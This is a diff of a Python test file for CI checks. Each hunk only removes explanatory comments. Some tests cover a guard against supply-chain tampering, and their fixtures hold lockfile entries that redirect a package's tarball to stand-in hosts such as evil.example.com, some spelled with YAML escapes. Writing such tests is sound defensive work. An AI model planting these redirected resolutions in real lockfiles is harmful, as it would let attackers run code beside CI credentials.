@@ -106,7 +106,6 @@ class SkillNodeTestDiscoveryTests(unittest.TestCase):
                 "const test = require('node:test');\ntest('ok', () => {});\n",
                 encoding="utf-8",
             )
-            # A skill with scripts/ code and no test/*.test.js.
             scripts_dir = root / "skills" / "tpm-untested" / "scripts"
             scripts_dir.mkdir(parents=True)
             (scripts_dir / "generate.js").write_text("module.exports = {};\n", encoding="utf-8")
@@ -218,7 +217,6 @@ class CiWorkflowTests(unittest.TestCase):
             with self.subTest(script=name):
                 self.assertIn(name, scripts)
                 self.assertIn(f"pnpm run {name}\n", text)
-        # Suites are discovered by glob, never listed by file name.
         self.assertNotIn(".test.mjs", text)
         self.assertNotIn("-p 'test_", text)
 
@@ -264,14 +262,12 @@ class CiWorkflowTests(unittest.TestCase):
         workflow = load_workflow(CI_WORKFLOW)
         job = workflow["jobs"]["cloud-agent"]
         self.assertEqual(job["name"], "checks / cloud-agent")
-        # Always runs, so it can be a required check: no path filter, no `if`, no `needs`.
         self.assertNotIn("needs", job)
         self.assertNotIn("if", job)
         self.assertNotIn("paths", workflow["on"]["pull_request"])
         self.assertNotIn("id-token", job["permissions"])
         runs = "\n".join(s.get("run", "") for s in job_steps(workflow, "cloud-agent"))
         self.assertIn("bash .cursor/install.sh", runs)
-        # The one shim is `hostname`; everything else install.sh needs runs for real.
         self.assertIn("/hostname", runs)
         self.assertNotIn("wk login", runs)
         self.assertNotIn("corepack", runs)
@@ -282,7 +278,6 @@ class CiWorkflowTests(unittest.TestCase):
         workflow = load_workflow(CI_WORKFLOW)
         job = workflow["jobs"]["marketplace-sync-install"]
         self.assertEqual(job["name"], "checks / marketplace-sync-install")
-        # Tag pushes skip the gate so a break on their `master` cannot block a release.
         self.assertEqual(job["if"], "github.ref_type != 'tag'")
         self.assertEqual(job["permissions"], {"contents": "read", "id-token": "write"})
         steps = job_steps(workflow, "marketplace-sync-install")
@@ -299,9 +294,6 @@ class CiWorkflowTests(unittest.TestCase):
             any("git clone" in r and "Workiva/ai-marketplace.git" in r for r in runs),
             "the install job clones ai-marketplace over SSH",
         )
-        # Their `master` is unpinned: nothing from it may run beside a credential, so
-        # every `run` line must be one of the known commands. A deny-list misses
-        # `pnpm test`, `npx tsx`, `node ./scripts/...`, and the like.
         allowed = (
             r"^set -euo pipefail$",
             r"^git clone --depth 1 --branch master git@github\.com:Workiva/ai-marketplace\.git ai-marketplace$",
@@ -342,12 +334,9 @@ class CiWorkflowTests(unittest.TestCase):
         pnpm_setup = next(
             i for i, s in enumerate(steps) if s.get("uses", "").startswith("pnpm/action-setup@")
         )
-        # Their checkout must exist to be checked, and no pnpm may start before the check.
         self.assertLess(clone, guards[0])
         self.assertLess(guards[0], pnpm_setup)
         self.assertLess(guards[0], install)
-        # The Artifactory login and every other step beyond checkout, the SSH key the clone
-        # needs, the clone and the guard itself run after the guard.
         credentials = [
             i
             for i, s in enumerate(steps)
@@ -401,8 +390,6 @@ class CiWorkflowTests(unittest.TestCase):
                     self.assertFalse({"registry-url", "token", "always-auth"} & set(step["with"]))
             self.assertNotIn("env", step)
 
-        # The job exists to run their two scripts; swapping one for `echo skip` or
-        # another script must fail here, not pass quietly.
         run_steps = [s for s in steps if "run" in s]
         self.assertEqual(
             [s["run"].strip() for s in run_steps],
@@ -473,15 +460,12 @@ def first_column_code_spans(section: str) -> list[str]:
 class MarketplacePnpmConfigGuardTests(unittest.TestCase):
     """The guard that keeps unreviewed pnpm hooks away from marketplace-sync-install's credentials."""
 
-    # The whole of Workiva/ai-marketplace's pnpm-workspace.yaml when this guard was written.
     REAL_WORKSPACE = "configDependencies:\n  '@workiva/pnpm-plugin-config': 2.0.30\n"
     ENTRY = "'@workiva/pnpm-plugin-config'"
     INTEGRITY = "sha512-wRi91+AkXXRB6YF1qaT7lN5lJMKWMipQ4YvqJNZ+/XBi1JF1HUvn68j020bjbcCBI+XDqJ/Weygr9g3BoxRs6g=="
     BOM = "\ufeff"
     REGISTRY = "https://workivaeast.jfrog.io/workivaeast/api/npm/npm-prod/"
     PLUGIN_INTEGRITY = "sha512-wRi91+AkXXRB6YF1qaT7lN5lJMKWMipQ4YvqJNZ+/XBi1JF1HUvn68j020bjbcCBI+XDqJ/Weygr9g3BoxRs6g=="
-    # Trimmed from Workiva/ai-marketplace's pnpm-lock.yaml: two documents, the plugin and
-    # a package with a tarball under our Artifactory, and an integrity-only package.
     REAL_LOCKFILE = f"""---
 lockfileVersion: '9.0'
 
@@ -769,7 +753,6 @@ snapshots:
         self.assertIn(".npmrc in the ai-marketplace checkout", proc.stderr)
 
     def test_blocks_a_nested_npmrc_anywhere_in_the_checkout(self) -> None:
-        # pnpm 11.16 ignored a workspace member's .npmrc in a probe; the guard fails closed.
         for nested in (
             "packages/app/.npmrc",
             "a/b/c/d/.npmrc",
@@ -868,8 +851,6 @@ snapshots:
     )
 
     def test_blocks_every_yaml_spelling_of_a_redirected_resolution(self) -> None:
-        # Each spelling was run on pnpm 11.16, which fetched the config dependency from the
-        # tarball URL; the first is the explicit-key form Bugbot reported on 0f5eedd.
         integrity = self.PLUGIN_INTEGRITY
         evil = "http://127.0.0.1:18082/plugin.tgz"
         anchor = f"x-r: &r {{integrity: {integrity}, tarball: {evil}}}\n\n"
@@ -970,7 +951,6 @@ snapshots:
         self.assertPasses(self.REAL_WORKSPACE, lockfile=self.REAL_LOCKFILE + extra)
 
     def test_blocks_yaml_escapes_and_control_bytes_in_the_lockfile(self) -> None:
-        # A double-quoted key could spell `tarball` or `resolution` through an escape.
         for extra in (
             '  "\\u0072esolution": {tarball: https://evil.example.com/x.tgz}\n',
             '  "\\x74arball": https://evil.example.com/x.tgz\n',
@@ -1092,7 +1072,6 @@ class BugbotRulesTests(unittest.TestCase):
 
 
 REVIEW_GUIDE = REPO_ROOT / "REVIEW.md"
-# H2 headings REVIEW.md shares with Workiva/tpm-utility-apps, so reviewers find the same sections.
 REVIEW_HEADINGS = [
     "How to use this file",
     "What matters most",
@@ -1139,7 +1118,6 @@ class ReviewGuideTests(unittest.TestCase):
         self.assertEqual(stale, [], 'remove these from "Routing clusters" in REVIEW.md')
 
 
-# Test, fixture, and skill files that hold sample people.
 SAMPLE_DATA_GLOBS = (
     "skills/**/*",
     "templates/**/*",
@@ -1147,9 +1125,7 @@ SAMPLE_DATA_GLOBS = (
     ".github/scripts/test_*.py",
 )
 SAMPLE_DATA_SUFFIXES = {".md", ".py", ".js", ".mjs", ".json", ".yaml", ".yml", ".html", ".txt"}
-# Corporate domains whose dotted addresses look like real employees.
 CORPORATE_DOMAIN = re.compile(r"^(workiva|webfilings)\.com$", re.IGNORECASE)
-# Dotted placeholders that are obviously invented.
 FICTIONAL_LOCAL_PARTS = {"jane.doe", "john.doe", "first.last", "someone.else"}
 SAMPLE_DATA_IGNORE = "sample-data-ignore:"
 EMAIL = re.compile(r"([A-Za-z0-9._%+-]+)@([A-Za-z0-9.-]+\.[A-Za-z]{2,})")
@@ -1254,7 +1230,6 @@ class NewSkillScaffoldTests(unittest.TestCase):
         self.assertEqual(errors, [])
         self.assertEqual(warnings, [])
 
-        # The temp tree holds only the new skill, so ignore "listed skill is missing" errors.
         manifest_errors = validate_marketplace.collect_errors(
             self.root / "marketplace.yaml", self.root, self.root / "skills"
         )
@@ -1289,7 +1264,6 @@ class CloudAgentBashrcTests(unittest.TestCase):
             env_file = root / "env.sh"
             env_file.write_text("export CLOUD_AGENT_HOOK_RAN=1\n", encoding="utf-8")
             bashrc = root / ".bashrc"
-            # The old installer appended the hook below Ubuntu's non-interactive return.
             stale_hook = f"[ -f {env_file} ] && . {env_file}\n"
             bashrc.write_text(
                 "# stock Ubuntu bashrc\n"
@@ -1311,7 +1285,6 @@ class CloudAgentBashrcTests(unittest.TestCase):
                         "set -euo pipefail",
                         f". {lib}",
                         f"CLOUD_ENV_FILE={env} prepend_cloud_agent_bashrc {rc}",
-                        # A second install must not duplicate the hook below the return.
                         f"CLOUD_ENV_FILE={env} prepend_cloud_agent_bashrc {rc}",
                         f"bash -c '. {rc}; printf %s \"hook=$CLOUD_AGENT_HOOK_RAN\"'",
                         "",
@@ -1389,7 +1362,6 @@ class CloudAgentRegistryAuthTests(unittest.TestCase):
     @staticmethod
     def _link(home: Path) -> subprocess.CompletedProcess[str]:
         lib = shlex.quote(str(REPO_ROOT / ".cursor" / "lib.sh"))
-        # Inherited values may predate the latest wk login; only the profile counts.
         env = {
             **os.environ,
             "HOME": str(home),
